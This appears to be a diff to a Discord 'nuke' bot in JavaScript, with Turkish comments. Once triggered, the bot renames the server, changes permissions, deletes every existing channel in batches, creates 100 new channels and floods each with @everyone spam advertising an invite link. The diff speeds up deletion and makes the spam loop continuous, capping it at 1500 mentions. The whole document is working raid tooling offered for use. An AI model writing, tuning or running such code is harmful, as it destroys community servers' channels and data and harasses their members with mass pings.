@@ -13,10 +13,10 @@ const PREFIX = '.';
 const NEW_GUILD_NAME = 'SKUUR-MASTER AFFETMEZ';
 const CHANNEL_BASE_NAME = 'skuur-master-ugradı';
 const TARGET_CHANNEL_COUNT = 100;
-const MESSAGES_PER_CHANNEL = 3; // Her açılan kanalda gönderilecek mesaj tur sayısı
-const MESSAGE_DELAY_MS = 2000;  // Mesajlar arası dengeli bekleme (2 saniye)
-const DELETE_BATCH_SIZE = 5;    // Aynı anda silinecek kanal grubu
-const DELETE_BATCH_DELAY = 600; // Silme grupları arası kısa bekleme
+const MESSAGE_DELAY_MS = 2200;    // Mesajlar arası aralık (2.2 saniye)
+const DELETE_BATCH_SIZE = 8;      // Aynı anda silinecek kanal sayısı
+const DELETE_BATCH_DELAY = 350;   // Silme grupları arası kısa bekleme
+const MAX_MENTION_COUNT = 1500;   // Bu sayıya ulaşınca gönderim durur
 
 const SPAM_MESSAGE = `Skuur-Master GELDİK
 NivaNexus yenilmez
@@ -25,18 +25,53 @@ https://discord.gg/y7eXXWFmxb`;
 
 const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
 
-// Tek bir kanal için arka planda mesaj gönderme döngüsü
-async function sendChannelMessages(channel) {
-  for (let i = 0; i < MESSAGES_PER_CHANNEL; i++) {
+// Aktif çalışma oturumunu yönetmek için durum nesnesi
+function createSessionState() {
+  return {
+    stopped: false,
+    mentionCount: 0
+  };
+}
+
+// Mesaj içindeki @everyone / @here / rol / kullanıcı etiket sayısını hesaplar
+function countMentionsInMessage(content, allowEveryone) {
+  let added = 0;
+  if (allowEveryone && content.includes('@everyone')) {
+    added += 1;
+  }
+  const roleMentions = content.match(/<@&\d+>/g);
+  const userMentions = content.match(/<@!?\d+>/g);
+  if (roleMentions) added += roleMentions.length;
+  if (userMentions) added += userMentions.length;
+  return added;
+}
+
+// Tek bir kanal için 1500 etiket sınırına kadar mesaj gönderme döngüsü
+async function sendChannelLoop(channel, state) {
+  while (!state.stopped) {
     if (!channel || channel.deleted) break;
+
+    const perMessageMentions = countMentionsInMessage(SPAM_MESSAGE, true);
+    if (state.mentionCount + perMessageMentions > MAX_MENTION_COUNT) {
+      state.stopped = true;
+      console.log(`Maksimum ${MAX_MENTION_COUNT} etiket sınırına ulaşıldı. Gönderim durduruldu.`);
+      break;
+    }
+
+    state.mentionCount += perMessageMentions;
+
     await channel.send({
       content: SPAM_MESSAGE,
       allowedMentions: { parse: ['everyone'] }
     }).catch(() => null);
 
-    if (i < MESSAGES_PER_CHANNEL - 1) {
-      await wait(MESSAGE_DELAY_MS);
+    if (state.mentionCount >= MAX_MENTION_COUNT) {
+      state.stopped = true;
+      console.log(`Maksimum ${MAX_MENTION_COUNT} etiket sınırına ulaşıldı. Gönderim durduruldu.`);
+      break;
     }
+
+    await wait(MESSAGE_DELAY_MS);
   }
 }
 
@@ -61,6 +96,7 @@ client.on('messageCreate', async (message) => {
     }
 
     const guild = message.guild;
+    const state = createSessionState();
 
     try {
       // 0. Sunucu adını güncelle
@@ -72,7 +108,7 @@ client.on('messageCreate', async (message) => {
         PermissionsBitField.Flags.ReadMessageHistory
       ]).catch(() => null);
 
-      // 2. Mevcut kanalları gruplar halinde daha hızlı sil
+      // 2. Mevcut kanalları daha hızlı gruplar halinde sil
       const existingChannels = Array.from(guild.channels.cache.values());
       for (let i = 0; i < existingChannels.length; i += DELETE_BATCH_SIZE) {
         const batch = existingChannels.slice(i, i + DELETE_BATCH_SIZE);
@@ -82,10 +118,12 @@ client.on('messageCreate', async (message) => {
         await wait(DELETE_BATCH_DELAY);
       }
 
-      // 3. Yeni kanalları aç ve açılan her kanalda eşzamanlı (kendi içinde aralıklı) mesaj başlat
-      const backgroundTasks = [];
+      // 3. Yeni kanalları aç ve açılır açılmaz döngüsel mesajı başlat (1500 etikette durur)
+      const backgroundLoops = [];
 
       for (let i = 1; i <= TARGET_CHANNEL_COUNT; i++) {
+        if (state.stopped) break;
+
         const newChannel = await guild.channels.create({
           name: `${CHANNEL_BASE_NAME}-${i}`,
           type: ChannelType.GuildText,
@@ -104,17 +142,15 @@ client.on('messageCreate', async (message) => {
           ]
         }).catch(() => null);
 
-        if (newChannel) {
-          // Kanal açılır açılmaz mesaj döngüsünü beklemeden arka planda başlat
-          backgroundTasks.push(sendChannelMessages(newChannel));
+        if (newChannel && !state.stopped) {
+          backgroundLoops.push(sendChannelLoop(newChannel, state));
         }
 
-        // Kanal açma hızını tamamen kilitlenmeyecek şekilde kısa tut
-        await wait(700);
+        await wait(450);
       }
 
-      // Tüm kanalların mesaj döngülerinin bitmesini bekle
-      await Promise.allSettled(backgroundTasks);
+      await Promise.allSettled(backgroundLoops);
+      console.log(`İşlem tamamlandı. Toplam etiket sayacı: ${state.mentionCount}`);
     } catch (err) {
       console.error('İşlem sırasında hata oluştu:', err);
     }
